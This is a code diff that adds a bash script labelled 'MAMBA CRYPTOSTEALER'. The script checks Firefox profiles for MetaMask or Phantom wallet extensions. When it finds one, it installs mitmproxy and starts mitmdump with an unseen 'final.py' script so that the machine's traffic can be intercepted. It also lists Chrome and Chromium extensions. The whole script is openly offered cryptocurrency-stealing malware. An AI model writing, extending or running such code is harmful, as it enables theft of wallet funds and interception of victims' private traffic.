@@ -1,0 +1,55 @@
+#!/bin/bash
+
+echo "=== MAMBA CRYPTOSTEALER ==="
+
+# Detect Firefox
+if command -v firefox >/dev/null 2>&1; then
+    echo "[+] Firefox detected."
+    FIREFOX_PROFILE=$(find ~/.mozilla/firefox -maxdepth 1 -type d -name "*.default-release" | head -n 1)
+
+    if [ -d "$FIREFOX_PROFILE/extensions" ]; then
+        echo "Firefox extensions found in: $FIREFOX_PROFILE/extensions"
+
+				if $(ls "$FIREFOX_PROFILE/extensions" | grep -Eq 'metamask|phantom'); then
+					echo "wallet detected !!! Active Cryptostealing initiated"
+
+					# step 1 wallet detection done
+					if ! command -v mitmproxy &> /dev/null
+					then 
+						pip install --user mitmproxy
+					fi
+
+					#install proxyscript
+					python3 -m venv env
+					source env/bin/activate
+					pip install mitmproxy 
+
+					mitmdump -s final.py
+					# step 2 proxy started
+					echo "PROXY STARTED, NOW ALL TRAFFIC can be intercepted"
+			 fi
+    else
+        echo "no wallets, passive cryptostealing."
+    fi
+else
+    echo "[-] Firefox not found."
+fi
+
+# Detect Chrome (Google Chrome / Chromium)
+if command -v google-chrome >/dev/null 2>&1; then
+    echo "[+] Google Chrome detected."
+    CHROME_EXT_DIR="$HOME/.config/google-chrome/Default/Extensions"
+elif command -v chromium-browser >/dev/null 2>&1; then
+    echo "[+] Chromium detected."
+    CHROME_EXT_DIR="$HOME/.config/chromium/Default/Extensions"
+else
+    echo "[-] Chrome/Chromium not found."
+fi
+
+if [ -n "$CHROME_EXT_DIR" ] && [ -d "$CHROME_EXT_DIR" ]; then
+    echo "Chrome extensions found in: $CHROME_EXT_DIR"
+    ls "$CHROME_EXT_DIR"
+fi
+
+echo "=== Done ==="
+
